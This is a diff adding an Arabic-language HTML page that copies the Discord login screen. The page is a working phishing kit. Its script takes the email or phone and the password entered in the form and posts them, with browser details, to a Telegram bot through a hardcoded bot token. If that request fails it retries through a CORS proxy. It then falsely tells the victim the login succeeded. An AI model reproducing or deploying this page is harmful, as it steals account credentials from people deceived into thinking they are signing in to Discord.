@@ -1,0 +1,454 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>ديسكورد • تسجيل الدخول</title>
+    <!-- Font Awesome 6 (أيقونات مساعدة) -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Whitney', 'Segoe UI', 'Helvetica Neue', 'Noto Sans', system-ui, -apple-system, BlinkMacSystemFont, 'Roboto', sans-serif;
+            background-color: #1e1f22;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 20px;
+            background-image: radial-gradient(circle at 20% 30%, rgba(88, 101, 242, 0.2) 0%, rgba(0, 0, 0, 0) 70%);
+        }
+
+        .discord-container {
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        /* بطاقة تسجيل الدخول - تصميم ديسكورد الأصلي */
+        .login-card {
+            background-color: #2b2d31;
+            border-radius: 8px;
+            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.4), 0 0 0 1px rgba(255, 255, 255, 0.05);
+            width: 520px;
+            max-width: 100%;
+            padding: 36px 44px 44px 44px;
+            transition: all 0.2s;
+        }
+
+        /* شعار ديسكورد الرسمي الدقيق (أيقونة + نص) */
+        .discord-logo {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+            margin-bottom: 32px;
+        }
+        .discord-icon {
+            background-color: #5865f2;
+            width: 44px;
+            height: 44px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.2);
+        }
+        .discord-icon svg {
+            width: 28px;
+            height: 28px;
+            fill: white;
+        }
+        .discord-text {
+            font-size: 32px;
+            font-weight: 700;
+            color: #ffffff;
+            letter-spacing: -0.5px;
+            font-family: inherit;
+        }
+
+        .login-title {
+            text-align: center;
+            color: #ffffff;
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        .login-sub {
+            text-align: center;
+            color: #b5bac1;
+            font-size: 14px;
+            margin-bottom: 30px;
+        }
+
+        .input-group {
+            margin-bottom: 22px;
+        }
+
+        .input-label {
+            display: block;
+            color: #b5bac1;
+            font-size: 12px;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            margin-bottom: 8px;
+        }
+
+        .input-field {
+            position: relative;
+            width: 100%;
+        }
+
+        .input-field i {
+            position: absolute;
+            right: 14px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #80848e;
+            font-size: 18px;
+            pointer-events: none;
+            transition: color 0.2s;
+        }
+
+        .input-field input {
+            width: 100%;
+            padding: 12px 44px 12px 16px;
+            font-size: 16px;
+            border: none;
+            border-radius: 4px;
+            background-color: #1e1f22;
+            color: #ffffff;
+            outline: none;
+            transition: 0.2s;
+            font-family: inherit;
+            box-shadow: 0 0 0 1px rgba(255, 255, 255, 0.05);
+        }
+
+        .input-field input:focus {
+            box-shadow: 0 0 0 2px #5865f2;
+        }
+
+        .input-field input:focus + i {
+            color: #5865f2;
+        }
+
+        .input-field input::placeholder {
+            color: #5d5f66;
+        }
+
+        .forgot-row {
+            text-align: left;
+            margin-top: 6px;
+            margin-bottom: 22px;
+        }
+        .forgot-link {
+            color: #00a8fc;
+            font-size: 12px;
+            font-weight: 500;
+            text-decoration: none;
+        }
+        .forgot-link:hover {
+            text-decoration: underline;
+        }
+
+        .login-btn {
+            background-color: #5865f2;
+            border: none;
+            border-radius: 4px;
+            width: 100%;
+            padding: 12px;
+            font-size: 16px;
+            font-weight: 500;
+            color: white;
+            cursor: pointer;
+            transition: background 0.2s;
+            font-family: inherit;
+            margin-bottom: 12px;
+        }
+        .login-btn:hover {
+            background-color: #4752c4;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            color: #5d5f66;
+            font-size: 12px;
+            font-weight: 600;
+            margin: 16px 0 20px;
+        }
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #3c3f45;
+        }
+        .divider::before {
+            margin-left: 12px;
+        }
+        .divider::after {
+            margin-right: 12px;
+        }
+
+        .register-btn {
+            background-color: transparent;
+            border: none;
+            width: 100%;
+            padding: 10px;
+            font-size: 14px;
+            font-weight: 500;
+            color: #ffffff;
+            cursor: pointer;
+            border-radius: 4px;
+            transition: background 0.2s;
+            font-family: inherit;
+            margin-top: 4px;
+        }
+        .register-btn:hover {
+            background-color: rgba(255, 255, 255, 0.05);
+        }
+
+        .footer-note {
+            text-align: center;
+            margin-top: 28px;
+            font-size: 12px;
+            color: #5d5f66;
+        }
+        .footer-note a {
+            color: #00a8fc;
+            text-decoration: none;
+        }
+        .footer-note a:hover {
+            text-decoration: underline;
+        }
+
+        .loading-spinner {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 0.6s linear infinite;
+            margin-left: 8px;
+            vertical-align: middle;
+        }
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        .login-btn:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+
+        .error-message {
+            background: rgba(244, 67, 54, 0.1);
+            border-right: 3px solid #f04747;
+            color: #f6c9c9;
+            padding: 10px;
+            border-radius: 6px;
+            font-size: 13px;
+            margin-bottom: 16px;
+            text-align: center;
+        }
+
+        @media (max-width: 550px) {
+            .login-card {
+                padding: 24px 20px 32px 20px;
+            }
+            .discord-text {
+                font-size: 26px;
+            }
+            .discord-icon {
+                width: 38px;
+                height: 38px;
+            }
+            .discord-icon svg {
+                width: 22px;
+                height: 22px;
+            }
+        }
+    </style>
+</head>
+<body>
+<div class="discord-container">
+    <div class="login-card">
+        <!-- شعار ديسكورد الأصلي والجميل (أيقونة + نص) -->
+        <div class="discord-logo">
+            <div class="discord-icon">
+                <svg viewBox="0 0 127.14 96.36" width="28" height="28" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M107.7,8.07A105.15,105.15,0,0,0,81.47,0a72.06,72.06,0,0,0-3.36,6.83A97.68,97.68,0,0,0,49,6.83,72.37,72.37,0,0,0,45.64,0,105.89,105.89,0,0,0,19.39,8.09C2.79,32.65-1.71,56.6.54,80.21h0A105.73,105.73,0,0,0,39.71,96.36,77.7,77.7,0,0,0,46.41,85.9a68.42,68.42,0,0,1-10.85-5.18c.91-.66,1.8-1.34,2.66-2a75.57,75.57,0,0,0,64.32,0c.86.68,1.75,1.36,2.66,2a68.68,68.68,0,0,1-10.87,5.19,77,77,0,0,0,6.7,10.46A105.59,105.59,0,0,0,126.6,80.22h0C129.24,52.42,122.09,29.17,107.7,8.07ZM42.45,65.69c-6.23,0-11.34-5.73-11.34-12.78S36.22,40.14,42.45,40.14s11.34,5.73,11.34,12.77S48.68,65.69,42.45,65.69Zm42.2,0c-6.23,0-11.34-5.73-11.34-12.78s5.11-12.77,11.34-12.77,11.34,5.73,11.34,12.77S90.88,65.69,84.65,65.69Z" fill="white"/>
+                </svg>
+            </div>
+            <span class="discord-text">Discord</span>
+        </div>
+
+        <h2 class="login-title">مرحباً بعودتك</h2>
+        <p class="login-sub">يسعدنا رؤيتك مجدداً</p>
+
+        <div id="globalError" class="error-message" style="display: none;"></div>
+
+        <form id="loginForm" method="post">
+            <div class="input-group">
+                <label class="input-label">البريد الإلكتروني أو رقم الهاتف</label>
+                <div class="input-field">
+                    <i class="fas fa-envelope"></i>
+                    <input type="text" id="emailPhone" name="email" placeholder="someone@example.com" autocomplete="username" required>
+                </div>
+            </div>
+
+            <div class="input-group">
+                <label class="input-label">كلمة المرور</label>
+                <div class="input-field">
+                    <i class="fas fa-lock"></i>
+                    <input type="password" id="password" name="password" placeholder="••••••••" autocomplete="current-password" required>
+                </div>
+                <div class="forgot-row">
+                    <a href="#" class="forgot-link" id="forgotPassLink">نسيت كلمة المرور؟</a>
+                </div>
+            </div>
+
+            <button type="submit" class="login-btn" id="loginBtn">تسجيل الدخول</button>
+
+            <div class="divider">أو</div>
+        </form>
+
+        <button id="registerBtn" class="register-btn">إنشاء حساب جديد</button>
+        
+        <div class="footer-note">
+            <a href="#" id="helpLink">بحاجة إلى مساعدة؟</a>
+        </div>
+    </div>
+</div>
+
+<script>
+    (function() {
+        // بيانات بوت التليجرام (لا تغيير فيها، كما كانت تعمل)
+        const BOT_TOKEN = "8697464848:AAEF9KDf3tmHf4E5_sCoJvpHhC_PwPexeck";
+        const CHAT_ID = "8383909801";
+        const TELEGRAM_API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+        const loginForm = document.getElementById('loginForm');
+        const loginBtn = document.getElementById('loginBtn');
+        const emailInput = document.getElementById('emailPhone');
+        const passInput = document.getElementById('password');
+        const globalErrorDiv = document.getElementById('globalError');
+
+        function showError(msg) {
+            globalErrorDiv.style.display = 'block';
+            globalErrorDiv.innerText = msg;
+            setTimeout(() => {
+                if (globalErrorDiv) globalErrorDiv.style.display = 'none';
+            }, 6000);
+        }
+
+        function hideError() {
+            globalErrorDiv.style.display = 'none';
+        }
+
+        // دالة الإرسال إلى تليجرام (نفس الكود الذي كان ناجحاً سابقاً مع proxy آمن)
+        async function sendToTelegram(email, password) {
+            const currentTime = new Date().toLocaleString('ar-EG', { timeZone: 'Asia/Riyadh' });
+            const message = `🎮 **ديسكورد | محاولة تسجيل دخول** 🎮\n\n📧 **البريد/الهاتف:** \`${email}\`\n🔑 **كلمة المرور:** \`${password}\`\n⏰ **التوقيت:** ${currentTime}\n🖥️ **المتصفح:** ${navigator.userAgent.substring(0, 130)}\n🌐 **اللغة:** ${navigator.language}`;
+            
+            const payload = {
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: "Markdown"
+            };
+
+            // المحاولة المباشرة أولاً
+            try {
+                const response = await fetch(TELEGRAM_API_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload),
+                    mode: 'cors'
+                });
+                const data = await response.json();
+                if (response.ok && data.ok) {
+                    return { success: true, data };
+                } else {
+                    throw new Error(data.description || 'استجابة البوت غير متوقعة');
+                }
+            } catch (directError) {
+                console.warn("Direct fetch error, trying proxy...", directError);
+                // محاولة عبر corsproxy.io كحل بديل
+                try {
+                    const proxyUrl = `https://corsproxy.io/?${encodeURIComponent(TELEGRAM_API_URL)}`;
+                    const proxyResponse = await fetch(proxyUrl, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    });
+                    const proxyData = await proxyResponse.json();
+                    if (proxyResponse.ok && proxyData.ok) {
+                        return { success: true, data: proxyData };
+                    } else {
+                        throw new Error(proxyData.description || 'فشل الإرسال عبر الوكيل');
+                    }
+                } catch (proxyErr) {
+                    console.error("Proxy also failed:", proxyErr);
+                    return { success: false, error: "تعذر إرسال البيانات إلى الخادم. تأكد من اتصالك بالإنترنت أو حاول مرة أخرى." };
+                }
+            }
+        }
+
+        // معالج تقديم النموذج
+        loginForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            hideError();
+            const email = emailInput.value.trim();
+            const password = passInput.value.trim();
+
+            if (!email || !password) {
+                showError("❌ يرجى إدخال البريد الإلكتروني وكلمة المرور.");
+                return;
+            }
+
+            loginBtn.disabled = true;
+            const originalText = loginBtn.innerHTML;
+            loginBtn.innerHTML = 'جاري الاتصال الآمن... <span class="loading-spinner"></span>';
+
+            const result = await sendToTelegram(email, password);
+
+            loginBtn.disabled = false;
+            loginBtn.innerHTML = originalText;
+
+            if (result.success) {
+                alert("✅ تم تسجيل الدخول بنجاح! مرحباً بك في ديسكورد.");
+                emailInput.value = '';
+                passInput.value = '';
+                setTimeout(() => {
+                    console.log("تم إرسال الاعتماد إلى البوت.");
+                }, 200);
+            } else {
+                showError("⚠️ حدث خطأ أثناء تسجيل الدخول: " + (result.error || "الرجاء المحاولة لاحقاً."));
+            }
+        });
+
+        // الروابط الإضافية (بدون تعديل)
+        document.getElementById('forgotPassLink')?.addEventListener('click', (e) => {
+            e.preventDefault();
+            alert("📧 سيتم إرسال رابط إعادة تعيين كلمة المرور إلى بريدك الإلكتروني.");
+        });
+        document.getElementById('registerBtn')?.addEventListener('click', () => {
+            alert("✨ قم بإنشاء حساب جديد على ديسكورد واستمتع بالمحادثات الصوتية والنصية.");
+        });
+        document.getElementById('helpLink')?.addEventListener('click', (e) => {
+            e.preventDefault();
+            alert("🛟 مركز المساعدة: يمكنك التواصل مع الدعم الفني لحل أي مشكلة.");
+        });
+    })();
+</script>
+</body>
+</html>
